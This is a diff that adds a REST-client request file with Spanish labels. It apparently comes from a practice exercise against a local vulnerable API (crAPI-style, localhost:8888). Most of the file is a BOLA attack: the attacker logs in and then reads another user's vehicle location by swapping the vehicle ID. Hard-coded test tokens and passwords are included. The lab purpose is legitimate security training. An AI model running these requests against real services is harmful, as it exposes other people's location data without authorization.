@@ -1,0 +1,51 @@
+### Login - Obtener token JWT
+POST http://localhost:8888/identity/api/auth/login
+Content-Type: application/json
+
+{
+    "email": "test@test.com",
+    "password": "Test1234!"
+}
+### Variables
+@token = eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJ0ZXN0QHRlc3QuY29tIiwiaWF0IjoxNzgxMjkxNTU0LCJleHAiOjE3ODE4OTYzNTQsInJvbGUiOiJ1c2VyIn0.jZk3Owo5fbh0j-NJ9zYQZzRXnzFb0wZNULHAqv7nTss2E8CRDF31jzzMyUvV_WQJklwuV5Gv-5FRe_jsPhxIHvPU_XD1-DP9Pupz6Mqz8yEf6RG-GOdTXPyCck9tDyy1dlUH-K5Z9KrpDokq87yKVicf5WlvYsLvpgvJlYOfoP05R5Sq-CzhmkEQrx3EtA-s5pnjetKunh5rFilfQcKO14KnAdAI0uOGeeJ313BUlRVzwwLGjdgGJnd1-mC_duCcTEWKwTABxSOMmOiCxaFgWeW5Eu6cfRhgpyHQ0-4pobzd54gaPO8UhsrGAUKJONTCcoYsCgOdm5H3M_KbQa-FyA
+
+### API1 - BOLA: Ver MI vehículo (legítimo)
+GET http://localhost:8888/identity/api/v2/vehicle/vehicles
+Authorization: Bearer {{token}}
+
+###  API1 - BOLA: Ver detalles de ubicación de vehículo
+GET http://localhost:8888/identity/api/v2/vehicle/{{vehicleId}}/location
+Authorization: Bearer {{token}}
+### API1 - BOLA: Acceder a vehículo de OTRO usuario (vulnerabilidad)
+GET http://localhost:8888/identity/api/v2/vehicle/68770154-169a-47c7-85a0-d4eb78b14983/location
+Authorization: Bearer {{token}}
+
+### API1 - BOLA: Intentar con ID diferente (vehículo ajeno)
+GET http://localhost:8888/identity/api/v2/vehicle/00000000-0000-0000-0000-000000000001/location
+Authorization: Bearer {{token}}
+### API1 - BOLA: Login como usuario atacante
+POST http://localhost:8888/identity/api/auth/login
+Content-Type: application/json
+
+{
+    "email": "test@test.com",
+    "password": "Test1234!"
+}
+
+### API1 - BOLA: Acceder al vehículo de la VÍCTIMA con token del ATACANTE
+GET http://localhost:8888/identity/api/v2/vehicle/UUID-DEL-VEHICULO-VICTIMA/location
+Authorization: Bearer {{token}}
+### Login como víctima
+POST http://localhost:8888/identity/api/auth/login
+Content-Type: application/json
+
+{
+    "email": "victim@test.com",
+    "password": "Test1234!"
+}
+### Ver vehículo de la víctima
+GET http://localhost:8888/identity/api/v2/vehicle/vehicles
+Authorization: Bearer eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJ2aWN0aW1AdGVzdC5jb20iLCJpYXQiOjE3ODEyOTI0MzQsImV4cCI6MTc4MTg5NzIzNCwicm9sZSI6InVzZXIifQ.Hw7MdfHG1bVShpblkGVYWUGsWG6ngPRgkyBgy9I6uRRN2xvYGCwQvNBlRA_UFDUu2cn74UG9nmrxu-mLXXcSiKGjlKk9bnALK_LiHmadydaLOLA7eESoYs_N5w-ucT4oyo37SwWwkFDV4EjFj5F8KBVpYEgroLO7Vpzm3QgTfzjsRJaKPrfxTp7e2gOwo0NzXZ5keMbOVVGsn_Qr5G7Ds4Oo2HtIsw2B73Y73vJeJGZU9ilDLPadX51HguF_hmdx9WqXx-BXFdXODvumhVXsjQLOZ4cEaOIoAgtWuV1PP0nbyNMtVooOpgiBRwJn2zQaE6jvsDSYk0-AATG9_xdlkA
+### API1 - BOLA: ATACANTE accede al vehículo de la VÍCTIMA
+GET http://localhost:8888/identity/api/v2/vehicle/bd457a04-d39a-4b21-a51a-b767fe8198bc/location
+Authorization: Bearer {{token}}
